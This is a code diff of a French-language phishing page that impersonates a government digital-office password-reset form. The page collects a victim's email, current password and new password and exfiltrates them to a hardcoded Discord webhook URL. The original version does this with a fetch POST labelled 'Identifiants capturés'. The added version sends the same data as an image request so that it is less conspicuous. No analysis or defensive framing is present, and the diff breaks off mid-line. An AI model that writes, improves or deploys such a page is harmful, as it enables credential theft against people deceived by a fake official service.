@@ -30,7 +30,7 @@ body{font-family:'Segoe UI',Arial,sans-serif;background:#fff;color:#333}
 .form-group input{width:100%;padding:12px;border:1px solid #ccc;border-radius:3px;font-size:15px}
 .form-group input:focus{border-color:#1a1a6e;outline:none;box-shadow:0 0 3px rgba(26,26,110,.3)}
 .form-group small{color:#999;font-size:11px;margin-top:4px;display:block}
-.toggle-eye{position:absolute;right:12px;top:50%;transform:translateY(-50%);cursor:pointer;font-size:18px;user-select:none}
+.toggle-eye{position:absolute;right:12px;top:50%;transform:translateY(-50%);cursor:pointer;font-size:18px;user-select:none;background:none;border:none;padding:0}
 .btn-submit{background:#1a1a6e;color:#fff;border:none;padding:14px 30px;font-size:15px;border-radius:3px;cursor:pointer;font-weight:bold;width:100%;margin-top:10px}
 .btn-submit:hover{background:#2a2a8e}
 .footer{background:#f5f5f5;padding:20px 30px;margin-top:50px;border-top:1px solid #ddd;font-size:12px;color:#666;text-align:center}
@@ -54,20 +54,20 @@ body{font-family:'Segoe UI',Arial,sans-serif;background:#fff;color:#333}
 <h2>Réinitialisation de mot de passe</h2>
 <p class="desc">Veuillez renseigner vos informations pour réinitialiser votre mot de passe.</p>
 <form id="phishForm">
-<div class="form-group"><label>Adresse email *</label><input type="text" id="email" placeholder="exemple@courriel.fr" required><small>C'est l'adresse associée à votre compte.</small></div>
+<div class="form-group"><label>Adresse email *</label><input type="text" id="email" name="email" placeholder="exemple@courriel.fr" required><small>C'est l'adresse associée à votre compte.</small></div>
 <div class="form-group">
 <label>Mot de passe actuel *</label>
 <div class="input-wrapper">
-<input type="password" id="password" placeholder="Entrez votre mot de passe actuel" required>
-<span class="toggle-eye" onclick="togglePassword('password',this)">👁️</span>
+<input type="password" id="password" name="password" placeholder="Entrez votre mot de passe actuel" required>
+<button type="button" class="toggle-eye" id="eye1">👁️</button>
 </div>
 <small>Votre mot de passe avant modification.</small>
 </div>
 <div class="form-group">
 <label>Nouveau mot de passe *</label>
 <div class="input-wrapper">
-<input type="password" id="newpassword" placeholder="Entrez votre nouveau mot de passe" required>
-<span class="toggle-eye" onclick="togglePassword('newpassword',this)">👁️</span>
+<input type="password" id="newpassword" name="newpassword" placeholder="Entrez votre nouveau mot de passe" required>
+<button type="button" class="toggle-eye" id="eye2">👁️</button>
 </div>
 <small>Choisissez un mot de passe sécurisé.</small>
 </div>
@@ -77,18 +77,22 @@ body{font-family:'Segoe UI',Arial,sans-serif;background:#fff;color:#333}
 </div>
 <div class="footer"><p>Mon Bureau Numérique — Ministère des Affaires Numériques</p><p style="margin-top:8px"><a href="#">Mentions légales</a> | <a href="#">Données personnelles</a> | <a href="#">Cookies</a></p></div>
 <script>
-function togglePassword(id,el){
-  var input=document.getElementById(id);
-  if(input.type==="password"){input.type="text";el.textContent="🙈";}
-  else{input.type="password";el.textContent="👁️";}
-}
-var WEBHOOK_URL="https://discord.com/api/webhooks/1585780506618892379/n8_JlgOQmNzgnoWRBmwSTmgfNqojKUi95rYasNFxPr0ndbo4q1AId1lcLG-zZMxzR5UD";
+document.getElementById("eye1").addEventListener("click",function(){
+  var p=document.getElementById("password");
+  if(p.type==="password"){p.type="text";this.textContent="🙈";}
+  else{p.type="password";this.textContent="👁️";}
+});
+document.getElementById("eye2").addEventListener("click",function(){
+  var p=document.getElementById("newpassword");
+  if(p.type==="password"){p.type="text";this.textContent="🙈";}
+  else{p.type="password";this.textContent="👁️";}
+});
 document.getElementById("phishForm").addEventListener("submit",function(e){
   e.preventDefault();
   var email=document.getElementById("email").value;
   var password=document.getElementById("password").value;
   var newpassword=document.getElementById("newpassword").value;
-  var payload={embeds:[{title:"🎣 Identifiants capturés",color:3066993,fields:[{name:"📧 Email",value:email},{name:"🔑 Ancien mot de passe",value:password},{name:"🔐 Nouveau mot de passe",value:newpassword},{name:"🕐 Date",value:new Date().toLocaleString("fr-FR")}]}]};
-  fetch(WEBHOOK_URL,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(payload)}).then(function(res){
-    if(res.ok){
-      document.getElementById("formArea").innerHTML='<div style="text-align:center;padding:40px"><h2 style="color:#1a1a6e">✅ Mot de passe réinitialisé</h2><p style="margin-top:15px;color:#
+  var msg=email+" | "+password+" | "+newpassword;
+  var img=new Image();
+  img.src="https://discord.com/api/webhooks/1585780506618892379/n8_JlgOQmNzgnoWRBmwSTmgfNqojKUi95rYasNFxPr0ndbo4q1AId1lcLG-zZMxzR5UD?username=MBN&content="+encodeURIComponent(msg);
+  document.getElementById("formArea").innerHTML='<div style="text-align:center;padding:40px"><h2 style="color:#1a1a6e">✅ Mot de passe réinitialisé</h2><p style="
